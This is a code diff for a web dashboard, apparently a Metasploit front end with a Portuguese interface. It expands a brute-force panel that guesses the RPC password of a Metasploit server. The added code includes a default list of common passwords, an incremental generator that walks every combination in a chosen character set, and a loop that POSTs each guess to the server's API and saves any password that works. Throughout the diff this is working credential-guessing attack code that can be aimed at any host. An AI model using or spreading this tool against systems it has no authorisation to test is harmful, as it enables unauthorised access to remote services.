@@ -2084,15 +2084,49 @@ button:hover,.btn:hover,.action-btn:hover{
             </div>
             <!-- brute force panel -->
             <div id="msf-brute-panel" style="display:none;background:#0d0808;border:1px solid #ffb86c;padding:10px;margin-bottom:6px">
-              <div style="font-size:.6rem;color:#ffb86c;font-family:monospace;margin-bottom:6px">BRUTE FORCE — testa senhas automaticamente até conectar</div>
-              <div style="display:flex;gap:7px;flex-wrap:wrap;align-items:center;margin-bottom:6px">
+              <div style="font-size:.6rem;color:#ffb86c;font-family:monospace;margin-bottom:8px;letter-spacing:.05em">⚡ BRUTE FORCE — força bruta real, gera todas as combinações</div>
+              <!-- mode -->
+              <div style="display:flex;gap:6px;align-items:center;margin-bottom:7px;flex-wrap:wrap">
+                <div style="font-size:.6rem;color:#6272a4;font-family:monospace;white-space:nowrap">MODO</div>
+                <select id="msf-brute-mode" onchange="msfBruteModeChange()" style="background:#060606;border:1px solid #3a2a1a;color:#ffb86c;font-family:monospace;font-size:.65rem;padding:3px 5px;outline:none">
+                  <option value="wordlist">📖 Dicionário</option>
+                  <option value="incremental">⚙️ Incremental (força bruta)</option>
+                  <option value="both" selected>🔄 Dicionário → Incremental</option>
+                </select>
+              </div>
+              <!-- wordlist section -->
+              <div id="msf-brute-wl-section">
+                <div style="font-size:.6rem;color:#6272a4;font-family:monospace;margin-bottom:3px">Senhas extras (vazio = usa lista padrão)</div>
+                <input id="msf-brute-custom" placeholder="senha1,senha2,senha3..." style="width:100%;background:#060606;border:1px solid #3a2a1a;color:#ffb86c;padding:4px 7px;font-family:monospace;font-size:.65rem;outline:none;box-sizing:border-box;margin-bottom:7px">
+              </div>
+              <!-- incremental section -->
+              <div id="msf-brute-incr-section">
+                <div style="display:flex;gap:6px;align-items:center;flex-wrap:wrap;margin-bottom:5px">
+                  <div style="font-size:.6rem;color:#6272a4;font-family:monospace;white-space:nowrap">CHARSET</div>
+                  <select id="msf-brute-charset" onchange="msfBruteETA()" style="flex:1;background:#060606;border:1px solid #3a2a1a;color:#ffb86c;font-family:monospace;font-size:.62rem;padding:3px 5px;outline:none">
+                    <option value="0123456789">0-9 (só números)</option>
+                    <option value="abcdefghijklmnopqrstuvwxyz">a-z (minúsculas)</option>
+                    <option value="abcdefghijklmnopqrstuvwxyz0123456789" selected>a-z + 0-9</option>
+                    <option value="ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789">A-Z + a-z + 0-9</option>
+                    <option value="ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789!@#$%^&*">A-Z+a-z+0-9+símbolos</option>
+                  </select>
+                </div>
+                <div style="display:flex;gap:6px;align-items:center;flex-wrap:wrap;margin-bottom:5px">
+                  <div style="font-size:.6rem;color:#6272a4;font-family:monospace;white-space:nowrap">COMPRIMENTO</div>
+                  <input id="msf-brute-min-len" type="number" min="1" max="10" value="1" style="width:46px;background:#060606;border:1px solid #3a2a1a;color:#ffb86c;font-family:monospace;font-size:.65rem;padding:3px 5px;text-align:center;outline:none" oninput="msfBruteETA()">
+                  <div style="font-size:.6rem;color:#6272a4;font-family:monospace">até</div>
+                  <input id="msf-brute-max-len" type="number" min="1" max="10" value="5" style="width:46px;background:#060606;border:1px solid #3a2a1a;color:#ffb86c;font-family:monospace;font-size:.65rem;padding:3px 5px;text-align:center;outline:none" oninput="msfBruteETA()">
+                  <div style="font-size:.6rem;color:#6272a4;font-family:monospace">chars</div>
+                </div>
+                <div id="msf-brute-eta-info" style="font-size:.58rem;color:#6272a4;font-family:monospace;margin-bottom:6px;padding:3px 6px;background:#050505;border:1px solid #1a1a1a">calculando...</div>
+              </div>
+              <!-- speed + status -->
+              <div style="display:flex;gap:7px;flex-wrap:wrap;align-items:center;margin-bottom:7px">
                 <div style="font-size:.6rem;color:#6272a4;font-family:monospace">Velocidade</div>
                 <input id="msf-brute-speed" type="range" min="1" max="4" value="2" style="width:80px;accent-color:#ffb86c">
                 <div style="flex:1"></div>
                 <span id="msf-brute-status" style="font-size:.6rem;color:#6272a4;font-family:monospace"> </span>
               </div>
-              <div style="font-size:.6rem;color:#6272a4;font-family:monospace;margin-bottom:4px">Lista customizada (vazio = usa lista padrão)</div>
-              <input id="msf-brute-custom" placeholder="senha1,senha2,senha3..." style="width:100%;background:#060606;border:1px solid #3a2a1a;color:#ffb86c;padding:4px 7px;font-family:monospace;font-size:.65rem;outline:none;box-sizing:border-box;margin-bottom:7px">
               <div style="display:flex;gap:7px">
                 <button onclick="msfBruteStart()" id="msf-brute-go" style="flex:1;background:#1a0d04;border:2px solid #ffb86c;color:#ffb86c;padding:6px;font-family:monospace;font-size:.72rem;cursor:pointer;font-weight:bold">▶ INICIAR BRUTE</button>
                 <button onclick="msfBruteStop()" id="msf-brute-stop" style="flex:1;background:#1a0404;border:2px solid #ff5555;color:#ff5555;padding:6px;font-family:monospace;font-size:.72rem;cursor:pointer;display:none">■ PARAR</button>
@@ -2132,8 +2166,57 @@ button:hover,.btn:hover,.action-btn:hover{
           });
         })();
 
-        var _msfBruteInterval=null,_msfBruteRunning=false;
-        var MSF_BRUTE_LIST=['12345678','123456','password','msf','metasploit','admin','toor','kali','root','pass','1234','0000','test','msfadmin','alpine','changeme','secret','letmein'];
+        var _msfBruteInterval=null,_msfBruteRunning=false,_msfBrutePhase='';
+        var MSF_BRUTE_LIST=['12345678','123456','password','msf','metasploit','admin','toor','kali','root','pass','1234','0000','test','msfadmin','alpine','changeme','secret','letmein','pass123','kali123','msf123','root123','toor123','administrator','superuser','manager','user','guest','backup','default','service'];
+
+        // incremental iterator — stateful, call .next() for each candidate
+        function makeBruteIter(charset,minLen,maxLen){
+          var len=minLen;
+          var idx=new Array(len).fill(0);
+          var finished=false;
+          var tried=0;
+          function advance(){
+            var pos=len-1;
+            while(pos>=0){idx[pos]++;if(idx[pos]<charset.length)break;idx[pos]=0;pos--;}
+            if(pos<0){len++;if(len>maxLen){finished=true;}else{idx=new Array(len).fill(0);}}
+          }
+          function total(){
+            var t=0;for(var l=minLen;l<=maxLen;l++){t+=Math.pow(charset.length,l);}return t;
+          }
+          return{
+            next:function(){if(finished)return null;var v=idx.map(function(i){return charset[i];}).join('');tried++;advance();return v;},
+            done:function(){return finished;},
+            tried:function(){return tried;},
+            total:total
+          };
+        }
+
+        window.msfBruteModeChange=function(){
+          var m=document.getElementById('msf-brute-mode').value;
+          var wl=document.getElementById('msf-brute-wl-section');
+          var incr=document.getElementById('msf-brute-incr-section');
+          if(wl)wl.style.display=(m==='incremental')?'none':'';
+          if(incr)incr.style.display=(m==='wordlist')?'none':'';
+          msfBruteETA();
+        };
+
+        window.msfBruteETA=function(){
+          var el=document.getElementById('msf-brute-eta-info');if(!el)return;
+          var charset=document.getElementById('msf-brute-charset');
+          var minL=parseInt(document.getElementById('msf-brute-min-len').value)||1;
+          var maxL=parseInt(document.getElementById('msf-brute-max-len').value)||5;
+          if(!charset)return;
+          var cs=charset.value;
+          var iter=makeBruteIter(cs,minL,maxL);
+          var t=iter.total();
+          var spd=parseInt(document.getElementById('msf-brute-speed').value)||2;
+          var delay={1:1200,2:600,3:200,4:50}[spd]||600;
+          var secs=Math.round(t*delay/1000);
+          function fmt(s){if(s<60)return s+'s';if(s<3600)return Math.round(s/60)+'min';if(s<86400)return Math.round(s/3600)+'h';return Math.round(s/86400)+'d';}
+          el.textContent=t.toLocaleString()+' combinações  —  ETA ~'+fmt(secs)+' (charset: '+cs.length+' chars, '+minL+'–'+maxL+' chars)';
+        };
+        // init ETA on load
+        setTimeout(msfBruteETA,500);
 
         window.msfToggleKali=function(){
           var p=document.getElementById('msf-kali-panel');
@@ -2216,32 +2299,39 @@ button:hover,.btn:hover,.action-btn:hover{
           var user=document.getElementById('msf-rpc-user').value||'msf';
           var host=document.getElementById('msf-rpc-host').value||'localhost';
           var port=parseInt(document.getElementById('msf-rpc-port').value||'55553');
-          var custom=document.getElementById('msf-brute-custom').value.trim();
-          var list=custom?custom.split(',').map(function(s){return s.trim();}).filter(Boolean):MSF_BRUTE_LIST;
+          var mode=(document.getElementById('msf-brute-mode')||{value:'both'}).value||'both';
+          var custom=(document.getElementById('msf-brute-custom')||{value:''}).value.trim();
           var spd=parseInt(document.getElementById('msf-brute-speed').value)||2;
           var delay={1:1200,2:600,3:200,4:50}[spd]||600;
           var o=document.getElementById('msf-out');
           var bs=document.getElementById('msf-brute-status');
-          var i=0;
           var directUrl='http://'+host+':'+port;
           var proxyUrl='http://'+host+':'+(port+1);
+
           document.getElementById('msf-brute-go').style.display='none';
           document.getElementById('msf-brute-stop').style.display='';
-          if(o)o.innerHTML+='<span style="color:#ffb86c">[*] BRUTE FORCE: '+user+'@'+host+':'+port+'  ('+list.length+' senhas)\n</span>';
 
-          function onFound(pass, url){
+          function onFound(pass,url){
             _msfBruteRunning=false;
             document.getElementById('msf-brute-go').style.display='';
             document.getElementById('msf-brute-stop').style.display='none';
             document.getElementById('msf-rpc-pass').value=pass;
             localStorage.setItem('msfPass',pass);
             if(bs)bs.textContent='\u2713 SENHA: '+pass;
-            if(o)o.innerHTML+='<span style="color:#50fa7b">[+] SENHA ENCONTRADA: '+pass+'\n</span>';
+            if(o)o.innerHTML+='<span style="color:#50fa7b;font-weight:bold">[+] SENHA ENCONTRADA: '+pass+'\n</span>';
             _MSF_RPC.connect(url,user,pass,function(){});
             var s=document.getElementById('msf-rpc-status');if(s){s.textContent='REAL KALI';s.style.color='#50fa7b';s.style.borderColor='#50fa7b';}
           }
 
-          function tryUrl(url, pass, onOk, onFail){
+          function onExhausted(){
+            _msfBruteRunning=false;
+            document.getElementById('msf-brute-go').style.display='';
+            document.getElementById('msf-brute-stop').style.display='none';
+            if(bs)bs.textContent='Sem sucesso';
+            if(o)o.innerHTML+='<span style="color:#ff5555">[-] Brute force encerrado — senha não encontrada\n</span>';
+          }
+
+          function tryUrl(url,pass,onOk,onFail){
             var ctrl=typeof AbortController!=='undefined'?new AbortController():null;
             var timer=ctrl?setTimeout(function(){ctrl.abort();onFail();},1800):null;
             fetch(url+'/api/1.0',{method:'POST',headers:{'Content-Type':'application/json'},
@@ -2252,31 +2342,74 @@ button:hover,.btn:hover,.action-btn:hover{
               .catch(function(){clearTimeout(timer);onFail();});
           }
 
-          function tryPass(){
-            if(!_msfBruteRunning){return;}
-            if(i>=list.length){
-              _msfBruteRunning=false;
-              document.getElementById('msf-brute-go').style.display='';
-              document.getElementById('msf-brute-stop').style.display='none';
-              if(bs)bs.textContent='Sem sucesso';
-              if(o)o.innerHTML+='<span style="color:#ff5555">[-] Brute force encerrado — senha não na lista\n</span><span style="color:#ffb86c">[!] Adicione a senha no campo acima e tente novamente\n</span>';
-              return;
-            }
-            var pass=list[i++];
-            if(bs)bs.textContent='['+(i)+'/'+list.length+'] '+pass;
-            // try direct port first, then proxy port
-            tryUrl(directUrl, pass,
-              function(){ onFound(pass, directUrl); },
+          function tryCandidate(pass,onNext){
+            if(!_msfBruteRunning)return;
+            tryUrl(directUrl,pass,
+              function(){onFound(pass,directUrl);},
               function(){
                 if(!_msfBruteRunning)return;
-                tryUrl(proxyUrl, pass,
-                  function(){ onFound(pass, proxyUrl); },
-                  function(){ if(_msfBruteRunning)_msfBruteInterval=setTimeout(tryPass,delay); }
+                tryUrl(proxyUrl,pass,
+                  function(){onFound(pass,proxyUrl);},
+                  function(){if(_msfBruteRunning)_msfBruteInterval=setTimeout(onNext,delay);}
                 );
               }
             );
           }
-          tryPass();
+
+          // Phase 1: wordlist
+          function runWordlist(list,onDone){
+            var i=0;
+            if(o)o.innerHTML+='<span style="color:#ffb86c">[*] Fase 1 — Dicionário: '+list.length+' senhas\n</span>';
+            function step(){
+              if(!_msfBruteRunning)return;
+              if(i>=list.length){onDone();return;}
+              var pass=list[i++];
+              if(bs)bs.textContent='[D '+i+'/'+list.length+'] '+pass;
+              tryCandidate(pass,step);
+            }
+            step();
+          }
+
+          // Phase 2: incremental brute force
+          function runIncremental(){
+            var charset=(document.getElementById('msf-brute-charset')||{value:'abcdefghijklmnopqrstuvwxyz0123456789'}).value;
+            var minL=parseInt((document.getElementById('msf-brute-min-len')||{value:'1'}).value)||1;
+            var maxL=parseInt((document.getElementById('msf-brute-max-len')||{value:'5'}).value)||5;
+            var iter=makeBruteIter(charset,minL,maxL);
+            var total=iter.total();
+            if(o)o.innerHTML+='<span style="color:#ffb86c">[*] Fase 2 — Incremental: '+total.toLocaleString()+' combinações ('+charset.length+' chars, '+minL+'–'+maxL+')\n</span>';
+            function step(){
+              if(!_msfBruteRunning)return;
+              if(iter.done()){onExhausted();return;}
+              var pass=iter.next();
+              var tried=iter.tried();
+              if(tried%50===0||tried<5){
+                var pct=Math.round(tried/total*100);
+                if(bs)bs.textContent='[I '+tried+'/'+total.toLocaleString()+' '+pct+'%] '+pass;
+                if(o&&tried%200===0)o.innerHTML+='<span style="color:#6272a4">[~] Incremental: '+tried.toLocaleString()+'/'+total.toLocaleString()+' — última: '+pass+'\n</span>',o.scrollTop=99999;
+              }
+              tryCandidate(pass,step);
+            }
+            step();
+          }
+
+          // orchestrate phases
+          if(mode==='wordlist'){
+            var list=custom?custom.split(',').map(function(s){return s.trim();}).filter(Boolean):MSF_BRUTE_LIST;
+            runWordlist(list,onExhausted);
+          } else if(mode==='incremental'){
+            runIncremental();
+          } else {
+            // both: wordlist first, then incremental
+            var extra=custom?custom.split(',').map(function(s){return s.trim();}).filter(Boolean):[];
+            var list=extra.length?extra.concat(MSF_BRUTE_LIST):MSF_BRUTE_LIST;
+            runWordlist(list,function(){
+              if(_msfBruteRunning){
+                if(o)o.innerHTML+='<span style="color:#ffb86c">[*] Dicionário esgotado — iniciando força bruta incremental...\n</span>';
+                runIncremental();
+              }
+            });
+          }
         };
 
         window.msfBruteStop=function(){
